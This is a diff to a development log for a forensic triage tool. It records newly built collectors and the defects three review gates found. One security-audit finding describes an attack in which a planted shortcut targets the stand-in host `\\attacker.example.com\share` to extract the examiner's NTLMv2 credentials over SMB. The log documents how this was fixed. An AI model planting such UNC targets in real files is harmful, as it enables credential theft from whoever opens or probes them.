@@ -331,6 +331,91 @@ records what could not be verified and why. Never tick on green tests alone.
 | A12 | **Scan-stat header** — paths scanned / analyzed / elapsed. Their real run: 1,014,900 paths in 0:11:11 (~1,500/sec) — our perf target, now a real number | report | [ ] |
 | A13 | **Whole-word keyword toggle** + **ZIP first-tier filename scan** + **Wi-Fi currently-visible networks** + **firewall info** + **Windows services** — smaller collector gaps read off their "Collected Files (14)" list | #4/#1/#6 | [ ] |
 
+**A9–A13 — built 2026-08-12/13, three gates run, tests 1010 → 1092.** All nine rows closed (A13a
+turned out to be already built — see below). Five real-host verified on this Mac; A10, A13c-Win/Linux
+and A13e are **Windows/Linux-only and have never executed**, tracked in `VM-TEST-PLAN.md`.
+
+*Two findings from probing before writing code — the discipline that caught A7's false premise:*
+**A13a was already built.** `KeywordMatcher.cs:167` makes whole-word the *default* with
+`<name>.substr.txt` as the opt-out ("IRS" should not fire on "SHIRT") — the row had been read off the
+OUTRIDER report without checking source. **A13c is impossible on macOS**: on macOS 26.2 the `airport`
+binary is removed, `system_profiler SPAirPortDataType` returns the interface + *current* network only
+(no neighbour list), and CoreWLAN `scanForNetworks` requires Location Services — a GUI prompt and a
+TCC record written **on the seized machine**. macOS therefore ships a disclosed unsupported result
+rather than a footprint-leaving scan.
+
+*Real-host results, this Mac:* **A9** — `Apple`/`iPhone 15 Pro` and `OnePlus`/`OnePlus Nord CE 2`,
+byte-matching independent `mdls` ground truth. **A13b** — 3 real host archives, 75/75, 66/66, 1/1
+central-directory entries, no extraction. **A13d** — `state=disabled, stealth_mode=off,
+block_all=disabled` + 9 allowed-app rows, matching live `socketfilterfw`. **A11/A12** — rendered in
+headless Chromium, settings table in `#scan-integrity` with its OFF rows, 1,617 items / 39 hits, **zero
+page errors** in both.
+
+**Built under unusual conditions, which is itself part of the record.** All three build agents were
+killed mid-work by a session limit and commits swept up partial work. The Linux Wi-Fi/firewall parsers
+were left **orphaned** — written, tested, zero callers — and were wired in afterwards. A9 and A13b
+reached the gates with **zero test coverage** (`grep -rn "Exif" tests/` returned 0).
+
+**Nine blocking defects across three gates, not one of which a green suite could see.**
+
+*Gate 1 (test-engineer), 1010 → 1075.* Found that four pure functions were trapped inside a
+`[SupportedOSPlatform("windows")]` class — which is precisely *why* they had no coverage — and moved
+them to the sibling parsers class the codebase already uses for this.
+
+*Gate 2 (code review): 6 blocking, → 1083.* **The disclosure and the behaviour were inverses, twice.**
+`nmcli dev wifi list` defaults to `--rescan auto`, which triggers a fresh radio scan whenever the last
+is >30s old — always true on a seized host — so **the tool was emitting probe frames while the
+footprint log stated verbatim that it had not** (fixed with `--rescan no`; NetworkManager <1.12
+rejects the flag and falls through to the emission-free `iw scan dump`). `IsOutsideSystemDirs` used a
+bare `StartsWith` with no separator boundary against paths that are usually `\SystemRoot\System32\…`
+rather than `C:\Windows\…`, so **every driver service on a normal Windows host** was flagged as
+outside the system dirs — hundreds of fabricated suspicious rows per scan. Localized (non-English)
+Windows made both new `netsh` parsers return **a silent zero with exit 0** — the `FsEventsCollector`
+class exactly. LNK `target_status: "missing"` was computed against the **examiner's** filesystem, so a
+file present on the evidence volume read as "the suspect deleted this." A13b's new `Archive Contents`
+facts carry `path` but no `category`, and two downstream tiers derive their work from "any fact with a
+path" — silently widening encryption triage to every walked `.zip` and, with a size-less hashset,
+forcing a **full-content MD5+SHA256 read of every archive, some twice**. And five settings rows
+asserted *outcomes* ("a physical memory image **was acquired**") that are false whenever the operation
+failed — in the one table meant to be the court-facing record of what the tool did.
+
+*Gate 3 (security audit): 3 blocking + 4 medium, → 1092.* **The worst finding of the round was an
+outbound credential leak.** Gate 2 had fixed the misattribution half of the LNK probe and stopped;
+when the target *is* the boot volume — i.e. exactly when the probe runs — an attacker-controlled
+`TargetPath` from a `.lnk` on the seized machine went straight into `File.GetAttributes`. A planted
+shortcut pointing at `\\attacker.example.com\share\x.docx` makes the **evidence machine** open an SMB
+connection to a destination the evidence chose and hand over an NTLMv2 challenge-response for the
+examiner's (typically elevated) account. And it was invisible: the host-rooted disclosure *returned
+early* on that exact path. Probing is now restricted to rooted local drive-letter paths, every refusal
+yields `undeterminable` with a reason, and the boot-volume branch discloses what it touches. The LNK
+probe also had **no aggregate budget**: 20,000 LNKs × 3s = ~16.6 hours, each timeout abandoning a
+thread-pool thread blocked in an uninterruptible syscall — enough to starve the pool every
+`Parallel.ForEachAsync` in the codebase depends on (now 2,000 probes / 2 minutes per scan). And the
+ZIP entry cap was enforced *after* the allocation it existed to prevent: `.Entries` forces .NET to
+materialise the entire central directory first, so a 200 MB archive of ~4.4M minimal records allocates
+>1 GB, several opened concurrently. The directory is now walked allocation-free before `ZipArchive` is
+constructed. Medium: `iptables -L -n` **autoloads kernel modules** on a host with no netfilter backend
+registered — now pre-checked against `/proc/net/ip_tables_names` and `/sys/module/nf_tables` and
+skipped rather than merely disclosed, since an unloaded backend means there are no rules to read
+anyway; a `..` segment in a service `ImagePath` defeated the outside-system-dirs test in the
+false-*negative* direction (now returns undeterminable rather than guessing); the settings table
+claimed an exhaustiveness it lacks; and untrusted command output was reaching facts without the
+codebase's own sanitizer.
+
+**Both escalated decisions resolved by the audit, and it was right on both.** The A9 EXIF gate *is*
+misleading — a blank camera field reads as "this file had no EXIF" — but the footprint log was the
+wrong instrument (it would have broken `NonQualifyingFacts_AreNeverTouched`, a deliberate invariant).
+It belongs in the A11 settings table this round introduced, as an always-On row stating the gate and
+that absence of attribution is not evidence about the file. The invariant is untouched. The LNK
+budget was escalated as "minutes of wall clock"; the real ceiling was ~16.6 hours plus pool
+starvation — blocking, not deferrable, and chasing it is what surfaced the credential leak at the same
+call site.
+
+**Left open deliberately, now tracked in `BACKLOG.md`:** `ExternalIpProbe`'s ungated HTTPS GET to
+`api.ipify.org` from the examined machine (`net-1`), the EXIF capability gap itself (`rpt-5`), the two
+missing settings rows (`rpt-6`), the three divergent `Sanitize` copies where the weakest has the most
+callers (`core-4`), ZIP64 now skipped-and-disclosed (`#3-4`), and four smaller rows.
+
 **A8 — built + real-host verified 2026-08-12.** Gateway #6 §6 Q2 was already LOCKED in A8's favour (active sweep permitted as an explicit opt-in, never default-on, fully disclosed; the lock itself said "v1 may ship passive-only… if the sweep needs its own careful round"), so no new gateway was required — this was that round.
 
 *Mechanism, chosen for being both the laziest and the correct one:* **no raw ARP crafting** (needs root, a per-OS socket surface, and effectively a packet library). Instead one UDP datagram per candidate host to port 9 (discard), reply never read, so the host's **own IP stack performs the ARP resolution as a side effect**; then re-read the SAME passive ARP path each collector already owned and diff pre vs post. Zero privilege, no new dependency, no child-process storm, and the parser/OUI lookup are reused verbatim. Lives in ONE OS-agnostic helper (`common/ActiveNetworkSweep.cs`) called by all three per-OS collectors — no forked copies, no per-OS divergence.
